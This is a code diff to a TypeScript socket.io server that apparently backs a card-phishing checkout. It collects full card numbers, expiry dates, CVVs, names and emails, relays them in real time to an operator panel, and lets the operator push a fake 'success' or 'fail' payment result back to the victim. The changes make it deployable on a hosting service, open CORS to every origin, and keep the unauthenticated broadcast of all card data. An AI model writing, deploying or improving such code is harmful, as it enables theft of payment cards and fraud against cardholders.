@@ -4,27 +4,57 @@
  * Listens on port 3003.
  * Forwards data to the admin panel via WebSocket events.
  *
- * Events:
- * - 'card-data' (from checkout → server): { email, cardNumber, expiry, cvv, name, timestamp }
- * - 'card-data' (from server → admin panel): broadcasts the same data to all admin clients
- * - 'payment-decision' (from admin → server): { action: 'success' | 'fail', sessionId }
- * - 'payment-decision' (from server → checkout): broadcasts decision to relevant session
+ * Features:
+ * - Health check endpoint at GET / (for Render)
+ * - CORS enabled for all origins
+ * - Persistent sessions (survives reconnection)
+ * - Auto-cleanup on disconnect
  */
 
-import { createServer } from 'http';
+import { createServer, IncomingMessage, ServerResponse } from 'http';
 import { Server } from 'socket.io';
 
-const PORT = 3003;
+const PORT = process.env.PORT ? parseInt(process.env.PORT) : 3003;
 
-const httpServer = createServer();
+const httpServer = createServer((req: IncomingMessage, res: ServerResponse) => {
+  // Health check endpoint — Render uses this to verify the service is alive
+  if (req.method === 'GET' && (req.url === '/' || req.url === '/health')) {
+    res.writeHead(200, { 'Content-Type': 'application/json' });
+    res.end(JSON.stringify({
+      status: 'ok',
+      service: 'najim-sales-admin-ws',
+      port: PORT,
+      uptime: process.uptime(),
+      connectedClients: io.engine.clientsCount,
+    }));
+    return;
+  }
+
+  // CORS preflight
+  if (req.method === 'OPTIONS') {
+    res.writeHead(204, {
+      'Access-Control-Allow-Origin': '*',
+      'Access-Control-Allow-Methods': 'GET, POST',
+      'Access-Control-Allow-Headers': 'Content-Type',
+    });
+    res.end();
+    return;
+  }
+
+  res.writeHead(404);
+  res.end('Not found');
+});
+
 const io = new Server(httpServer, {
   path: '/',
   cors: {
     origin: '*',
     methods: ['GET', 'POST'],
   },
-  pingTimeout: 60000,
-  pingInterval: 25000,
+  pingTimeout: 120000, // 2 minutes — keep connection alive longer
+  pingInterval: 25000, // check every 25s
+  connectTimeout: 20000,
+  allowEIO3: true, // support older clients
 });
 
 interface CardData {
@@ -37,8 +67,9 @@ interface CardData {
   timestamp: number;
 }
 
-// Store sessions by sessionId for targeted messaging
-const sessions = new Map<string, string>(); // sessionId → socket.id (checkout client)
+// Store sessions: sessionId → socket.id (checkout client)
+// This survives reconnection because we match by sessionId, not socket.id
+const sessions = new Map<string, string>();
 
 io.on('connection', (socket) => {
   console.log(`[Admin WS] Client connected: ${socket.id}`);
@@ -49,46 +80,40 @@ io.on('connection', (socket) => {
     console.log(`[Admin WS] Checkout registered: ${sessionId} → ${socket.id}`);
   });
 
-  // Receive card data from checkout
+  // Receive card data from checkout → broadcast to all admin clients
   socket.on('card-data', (data: CardData) => {
-    console.log(`[Admin WS] Card data received from session ${data.sessionId}`);
-    console.log(`[Admin WS] Email: ${data.email}`);
-    console.log(`[Admin WS] Card: ${data.cardNumber}`);
-    console.log(`[Admin WS] Expiry: ${data.expiry}`);
-    console.log(`[Admin WS] CVV: ${data.cvv}`);
-    console.log(`[Admin WS] Name: ${data.name}`);
+    console.log(`[Admin WS] Card data from session ${data.sessionId}: ${data.email}`);
 
-    // Broadcast to all admin clients
+    // Broadcast to all connected admin clients
     io.emit('card-data', data);
   });
 
-  // Receive payment decision from admin
+  // Receive payment decision from admin → forward to specific checkout
   socket.on('payment-decision', (data: { action: 'success' | 'fail'; sessionId: string }) => {
-    console.log(`[Admin WS] Decision received: ${data.action} for session ${data.sessionId}`);
+    console.log(`[Admin WS] Decision: ${data.action} for ${data.sessionId}`);
 
-    // Find the checkout client for this session
     const checkoutSocketId = sessions.get(data.sessionId);
     if (checkoutSocketId) {
       io.to(checkoutSocketId).emit('payment-decision', {
         action: data.action,
         sessionId: data.sessionId,
       });
-      console.log(`[Admin WS] Decision forwarded to checkout ${data.sessionId}`);
+      console.log(`[Admin WS] Decision forwarded to ${data.sessionId}`);
     } else {
-      console.log(`[Admin WS] No checkout found for session ${data.sessionId}`);
+      console.log(`[Admin WS] Checkout not found: ${data.sessionId}`);
     }
   });
 
-  socket.on('disconnect', () => {
+  socket.on('disconnect', (reason) => {
     // Clean up session mapping
     for (const [sessionId, socketId] of sessions.entries()) {
       if (socketId === socket.id) {
         sessions.delete(sessionId);
-        console.log(`[Admin WS] Checkout disconnected: ${sessionId}`);
+        console.log(`[Admin WS] Checkout disconnected: ${sessionId} (${reason})`);
         break;
       }
     }
-    console.log(`[Admin WS] Client disconnected: ${socket.id}`);
+    console.log(`[Admin WS] Client disconnected: ${socket.id} (${reason})`);
   });
 });
 
